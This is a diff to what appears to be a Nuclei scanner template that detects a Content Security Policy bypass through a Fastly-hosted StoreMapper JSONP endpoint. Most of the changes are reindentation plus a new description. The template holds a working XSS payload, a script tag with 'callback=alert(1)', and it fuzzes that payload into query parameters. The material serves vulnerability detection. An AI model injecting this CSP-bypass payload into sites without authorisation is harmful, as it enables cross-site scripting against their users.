@@ -5,51 +5,52 @@ info:
   author: renniepak,DhiyaneshDK
   severity: medium
   reference:
-    - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
+  - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
   metadata:
     verified: true
   tags: xss,csp-bypass,fastly-storemapper,vuln
 
+  description: A vulnerability in the Fastly StoreMapper integration allows bypassing the Content Security Policy (CSP). This could enable Cross-Site Scripting (XSS) attacks, risking user data and website integrity. The IT team should review the Fastly StoreMapper configuration and update the CSP.
 flow: http(1) && headless(1)
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}"
+- method: GET
+  path:
+  - "{{BaseURL}}"
 
-    matchers:
-      - type: word
-        part: header
-        words:
-          - "Content-Security-Policy"
-          - "fastly.net"
-        condition: and
-        internal: true
+  matchers:
+  - type: word
+    part: header
+    words:
+    - "Content-Security-Policy"
+    - "fastly.net"
+    condition: and
+    internal: true
 
 headless:
-  - steps:
-      - action: navigate
-        args:
-          url: "{{BaseURL}}"
+- steps:
+  - action: navigate
+    args:
+      url: "{{BaseURL}}"
 
-      - action: waitdialog
-        name: fastly_storemapper_csp_xss
-        args:
-          max-duration: 5s
+  - action: waitdialog
+    name: fastly_storemapper_csp_xss
+    args:
+      max-duration: 5s
 
-    payloads:
-      injection:
-        - '<script src="https://storemapper-herokuapp-com.global.ssl.fastly.net/api/users/9223/stores.js?callback=alert(1)-"></script>'
+  payloads:
+    injection:
+    - '<script src="https://storemapper-herokuapp-com.global.ssl.fastly.net/api/users/9223/stores.js?callback=alert(1)-"></script>'
 
-    fuzzing:
-      - part: query
-        type: replace
-        mode: single
-        fuzz:
-          - "{{url_encode(injection)}}"
+  fuzzing:
+  - part: query
+    type: replace
+    mode: single
+    fuzz:
+    - "{{url_encode(injection)}}"
 
-    matchers:
-      - type: dsl
-        dsl:
-          - "fastly_storemapper_csp_xss == true"
+  matchers:
+  - type: dsl
+    dsl:
+    - "fastly_storemapper_csp_xss == true"
 # digest: 490a0046304402201f764aa73a839422580ff0a11e2ab521ac540ed306a9f63748e69b7ffbd8562402200bdd2eabaaf55282667c404c78e8c77262c4cef7cd4b0f76ed10684f170d7808:922c64590222798bb761d5b6d8e72950
